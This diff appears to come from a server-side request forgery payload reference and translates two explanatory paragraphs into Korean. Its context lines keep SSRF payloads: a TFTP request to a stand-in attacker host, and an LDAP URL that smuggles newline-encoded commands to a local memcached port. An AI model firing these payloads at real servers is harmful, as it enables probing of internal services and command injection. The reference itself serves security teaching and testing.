@@ -46,7 +46,7 @@
 
 ## Methodology
 
-SSRF is a security vulnerability that occurs when an attacker manipulates a server to make HTTP requests to an unintended location. This happens when the server processes user-provided URLs or IP addresses without proper validation.
+SSRF는 공격자가 서버의 동작을 조작해 의도하지 않은 곳으로 HTTP 요청을 보내게 만드는 보안 취약점입니다. 서버가 사용자가 제공한 URL이나 IP 주소를 제대로 검증하지 않고 처리할 때 발생합니다.
 
 Common exploitation paths:
 
@@ -368,7 +368,7 @@ ssrf.php?url=tftp://evil.com:12346/TESTUDPPACKET
 
 ### LDAP
 
-Lightweight Directory Access Protocol. It is an application protocol used over an IP network to manage and access the distributed directory information service.
+Lightweight Directory Access Protocol은 IP 네트워크에서 분산 디렉터리 정보 서비스를 관리하고 이용할 때 쓰는 애플리케이션 프로토콜입니다.
 
 ```powershell
 ssrf.php?url=ldap://localhost:11211/%0astats%0aquit
